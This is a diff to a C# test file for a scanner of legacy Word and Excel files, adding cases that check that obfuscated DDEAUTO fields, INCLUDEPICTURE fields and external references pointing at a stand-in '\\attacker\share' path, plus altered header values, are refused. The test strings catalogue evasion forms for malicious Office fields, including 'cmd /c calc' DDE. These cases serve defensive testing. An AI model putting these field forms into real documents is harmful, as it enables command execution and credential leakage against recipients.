@@ -96,6 +96,20 @@ public class LegacyStructureTests
         Assert.False(result.IsScanned);
     }
 
+    // The format allows one value for each. A reader that trusts another one would look for the streams elsewhere.
+    [Theory]
+    [InlineData(26, 4)]  // version 4 has larger sectors
+    [InlineData(56, 64)] // size from which a stream is stored in ordinary sectors
+    public async Task LegacyScan_HeaderThatReadersInterpretDifferently_IsRefused(int offset, ushort value)
+    {
+        var file = CfbBuilder.Word().Build();
+        BinaryPrimitives.WriteUInt16LittleEndian(file.AsSpan(offset), value);
+
+        var result = await Scan(file, "a.doc");
+
+        Assert.False(result.IsClean);
+    }
+
     // ---- Word ----
 
     [Theory]
@@ -122,6 +136,56 @@ public class LegacyStructureTests
         var result = await Scan(CfbBuilder.Word(text), "a.doc");
 
         Assert.False(result.IsClean);
+    }
+
+    private const string NetworkPicture = "\"\\\\\\\\attacker\\\\share\\\\x.png\"";
+
+    public static TheoryData<string, string> UnusualWordFields => new()
+    {
+        { "tab in front of the name", "\u0013\tDDEAUTO service topic\u0015" },
+        { "quotes in front of the name", "\u0013\"' DDEAUTO service topic\u0015" },
+        { "tab after the name", "\u0013DDEAUTO\tservice topic\u0015" },
+        { "line break after the name", "\u0013DDEAUTO\vservice topic\u0015" },
+        { "many spaces in front of the name", "\u0013" + new string(' ', 400) + "DDEAUTO service topic\u0015" },
+        { "more spaces than are read", "\u0013" + new string(' ', 5000) + "DDEAUTO service topic\u0015" },
+        { "target further away than is read", "\u0013INCLUDEPICTURE " + new string(' ', 5000) + NetworkPicture + "\u0015" },
+        { "name computed by another field", "\u0013 \u0013 QUOTE \"DDE\" \u0014DDE\u0015 service topic \u0014x\u0015" },
+        { "target after a nested field", "\u0013INCLUDEPICTURE \\c \u0013 PAGE \u00141\u0015 " + NetworkPicture + "\u0014\u0015" },
+        { "network path in a later argument", "\u0013INCLUDEPICTURE \"x.png\" " + NetworkPicture + "\u0014\u0015" },
+    };
+
+    [Theory]
+    [MemberData(nameof(UnusualWordFields))]
+    public async Task WordScan_DangerousFieldInAnUnusualForm_IsRefused(string form, string field)
+    {
+        var narrow = await Scan(CfbBuilder.Word(TestFiles.Ascii(field)), "a.doc");
+        var wide = await Scan(CfbBuilder.Word(TestFiles.Utf16(field)), "a.doc");
+
+        Assert.False(narrow.IsClean, form);
+        Assert.False(wide.IsClean, form);
+    }
+
+    [Fact]
+    public async Task WordScan_ZeroInFrontOfTheTarget_IsRefused()
+    {
+        var result = await Scan(CfbBuilder.Word(TestFiles.Ascii("\u0013INCLUDEPICTURE \0" + NetworkPicture + "\u0015")), "a.doc");
+
+        Assert.False(result.IsClean);
+    }
+
+    [Theory]
+    [InlineData("\u0013 IF \u0013 PAGE \u00141\u0015 = 1 \"first\" \"other\" \u0014first\u0015")]
+    [InlineData("\u0013 HYPERLINK \"https://example.com/\" \\o \"\u0013 TITLE \u0014t\u0015\" \u0014x\u0015")]
+    [InlineData("\u0013\u0013\u0013\u0014\u0015")]                 // field marks as they occur in binary data
+    [InlineData("\u0013\u0013AB\u0002\u0007 \u0015")]
+    [InlineData("\u0013\u0013A b\u0015")]
+    public async Task WordScan_NestedFieldsAndStrayMarks_AreClean(string text)
+    {
+        var narrow = await Scan(CfbBuilder.Word(TestFiles.Ascii(text)), "a.doc");
+        var wide = await Scan(CfbBuilder.Word(TestFiles.Utf16(text)), "a.doc");
+
+        Assert.True(narrow.IsClean, narrow.Message);
+        Assert.True(wide.IsClean, wide.Message);
     }
 
     [Fact]
@@ -185,6 +249,7 @@ public class LegacyStructureTests
     [InlineData("cmd\u0003/c calc", "DDE")]
     [InlineData("\u0001\u0001@attacker\u0003share\u0003book.xls", "network path")]
     [InlineData("\\\\attacker\\share\\book.xls", "network path")]
+    [InlineData("\u0001\u0005&\\\\attacker\\share\\finance\\2026\\book.xls", "network path")] // "&" is the length, 38
     public async Task ExcelScan_DangerousExternalReference_IsRefused(string path, string expected)
     {
         var narrow = await Scan(Workbook(new Records().Add(SupBook, SupBookBody(path, wide: false))), "a.xls");
